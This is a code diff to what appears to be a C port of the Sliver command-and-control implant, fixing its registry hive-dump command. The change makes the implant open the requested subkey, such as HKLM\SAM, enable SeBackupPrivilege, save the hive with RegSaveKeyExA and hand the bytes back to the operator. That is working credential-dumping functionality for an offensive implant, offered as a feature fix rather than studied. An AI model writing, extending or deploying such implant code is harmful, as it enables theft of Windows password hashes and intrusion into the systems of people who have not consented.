@@ -6,6 +6,7 @@
 #include "sliver/registry.h"
 
 #include "sliver/log.h"
+#include "sliver/privs.h"
 
 #include <windows.h>
 
@@ -243,10 +244,19 @@ int sliver_reg_values(const char *hive, const char *path, char (*names)[256], in
 }
 
 
-/* Dumps a hive to a temporary file and returns its bytes (RegistryReadHive). */
+/* Dumps a hive to a temporary file and returns its bytes (RegistryReadHive).
+ *
+ * Two things the first implementation got wrong, both visible to the operator as "read-hive does
+ * not work":
+ *  - it saved `root_hive` itself and ignored `requested_hive`, so `read-hive HKLM\SAM` dumped the
+ *    whole of HKLM. The Go implant opens RootHive\RequestedHive and saves *that* key.
+ *  - it never enabled SeBackupPrivilege, which RegSaveKeyEx requires. The Go implant enables it
+ *    first (priv.SePrivEnable), so on an elevated implant the command works. */
 int sliver_reg_read_hive(const char *root_hive, const char *requested_hive, uint8_t **out,
                          size_t *out_len) {
   HKEY root = hive_from_name(root_hive);
+  HKEY hive_key = NULL;
+  int close_key = 0;
   char temp_dir[MAX_PATH];
   char temp_file[MAX_PATH];
   DWORD got = 0;
@@ -264,16 +274,37 @@ int sliver_reg_read_hive(const char *root_hive, const char *requested_hive, uint
   (void)snprintf(temp_file, sizeof(temp_file), "%ssliver-hive-%lu.dat", temp_dir,
                  (unsigned long)GetCurrentProcessId());
   (void)DeleteFileA(temp_file);
-  /* Requires SeBackupPrivilege; a normal user gets ERROR_PRIVILEGE_NOT_HELD (1314). */
-  if (RegSaveKeyExA(root, temp_file, NULL, REG_LATEST_FORMAT) != ERROR_SUCCESS) {
+  /* Name the key the request asked for: saving the root instead of the subkey answered a
+   * question the operator did not ask. */
+  if (requested_hive != NULL && requested_hive[0] != 0) {
+    if (RegOpenKeyExA(root, requested_hive, 0, KEY_READ, &hive_key) != ERROR_SUCCESS) {
+      LOG_DEBUG("registry: RegOpenKeyEx(%s\\%s) failed (%lu)", root_hive, requested_hive,
+                (unsigned long)GetLastError());
+      return -1;
+    }
+    close_key = 1;
+  } else {
+    hive_key = root;
+  }
+  /* RegSaveKeyEx needs SeBackupPrivilege. Enabling it can fail on a non-elevated token
+   * (ERROR_NOT_ALL_ASSIGNED); the save below then fails with ERROR_PRIVILEGE_NOT_HELD and the
+   * handler reports that. */
+  (void)sliver_priv_enable("SeBackupPrivilege");
+  if (RegSaveKeyExA(hive_key, temp_file, NULL, REG_LATEST_FORMAT) != ERROR_SUCCESS) {
     LOG_DEBUG("registry: RegSaveKeyEx(%s\\%s) failed (%lu)", root_hive,
               requested_hive != NULL ? requested_hive : "",
               (unsigned long)GetLastError());
+    if (close_key) {
+      (void)RegCloseKey(hive_key);
+    }
     return -1;
   }
   f = fopen(temp_file, "rb");
   if (f == NULL) {
     (void)DeleteFileA(temp_file);
+    if (close_key) {
+      (void)RegCloseKey(hive_key);
+    }
     return -1;
   }
   (void)fseek(f, 0, SEEK_END);
@@ -282,21 +313,34 @@ int sliver_reg_read_hive(const char *root_hive, const char *requested_hive, uint
   if (size <= 0 || size > (32 * 1024 * 1024)) {
     (void)fclose(f);
     (void)DeleteFileA(temp_file);
+    if (close_key) {
+      (void)RegCloseKey(hive_key);
+    }
     return -1;
   }
   buf = (uint8_t *)malloc((size_t)size);
   if (buf == NULL) {
     (void)fclose(f);
     (void)DeleteFileA(temp_file);
+    if (close_key) {
+      (void)RegCloseKey(hive_key);
+    }
     return -1;
   }
   if (fread(buf, 1, (size_t)size, f) != (size_t)size) {
     free(buf);
     (void)fclose(f);
     (void)DeleteFileA(temp_file);
+    if (close_key) {
+      (void)RegCloseKey(hive_key);
+    }
     return -1;
   }
   (void)fclose(f);
+  if (close_key) {
+    (void)RegCloseKey(hive_key);
+  }
+
   (void)DeleteFileA(temp_file);
   *out = buf;
   *out_len = (size_t)size;
